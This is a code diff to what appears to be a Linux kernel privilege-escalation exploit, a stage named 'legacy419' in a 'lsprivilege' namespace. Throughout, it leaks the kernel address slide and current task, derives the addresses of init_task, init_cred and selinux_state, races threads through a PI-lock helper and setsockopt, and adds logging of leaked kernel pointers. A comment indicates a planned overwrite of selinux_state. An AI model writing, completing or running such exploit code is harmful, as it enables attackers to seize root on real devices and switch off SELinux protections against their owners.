@@ -315,14 +315,16 @@ namespace lsprivilege::session::backend {
                 s->stamp_ret = setsockopt(s->sock, IPPROTO_IP, 43, buf, sizeof(buf));
             }
             s->w_stamped = 1;
-            for (;;) {
+            {
                 int seen = 0;
-                if (s->cl_req != seen) {
-                    seen = s->cl_req;
-                    s->cl_ret = lock_pi_to(&f[5], kCleanupTimeoutMs);
-                    s->cl_done = seen;
+                for (;;) {
+                    if (s->cl_req != seen) {
+                        seen = s->cl_req;
+                        s->cl_ret = lock_pi_to(&f[5], kCleanupTimeoutMs);
+                        s->cl_done = seen;
+                    }
+                    sched_yield();
                 }
-                sched_yield();
             }
         }
         void *hb_thr(void *arg) {
@@ -397,10 +399,15 @@ namespace lsprivilege::session::backend {
             s.stamp_go = 1;
             for (int i = 0; i < 3000 && !s.w_stamped; i++) ms(1);
             if (!s.w_stamped) { pr_warning("legacy419: W did not stamp\n"); cleanup_stage(s); return false; }
-            pr_info("legacy419: w stamped\n");
+            pr_info("legacy419: w stamped ret=%d pc=%016llx right=%016llx task=%016llx lock=%016llx\n",
+                    s.stamp_ret, (unsigned long long) s.pc, (unsigned long long) s.right,
+                    (unsigned long long) s.task, (unsigned long long) s.lock);
             ms(30);
             s.hb_go = 1;
+            for (int i = 0; i < 3000 && !s.hb_started; i++) ms(1);
+            pr_info("legacy419: hb started=%d\n", s.hb_started);
             ms(300);
+            pr_info("legacy419: hb done=%d ret=%d\n", s.hb_done, s.hb_ret);
             cleanup_stage(s);
             return true;
         }
@@ -433,8 +440,10 @@ namespace lsprivilege::session::backend {
         if (s.sock < 0) return StageResult::Failed;
         if (!leak_slide(s) || !leak_current(s)) { close(s.sock); return StageResult::Failed; }
         s.task = s.text + s.init_task;
-        pr_info("legacy419: text=%016llx current=%016llx\n",
-                (unsigned long long) s.text, (unsigned long long) s.cur);
+        pr_info("legacy419: text=%016llx current=%016llx init_task=%llx init_cred=%llx selinux=%llx task_cred=%x\n",
+                (unsigned long long) s.text, (unsigned long long) s.cur,
+                (unsigned long long) s.init_task, (unsigned long long) s.init_cred,
+                (unsigned long long) s.selinux_state, s.task_cred);
         /* r1: selinux_state = &init_stack */
         bool ok = false;
         for (int attempt = 0; attempt < 3 && !ok; attempt++) {
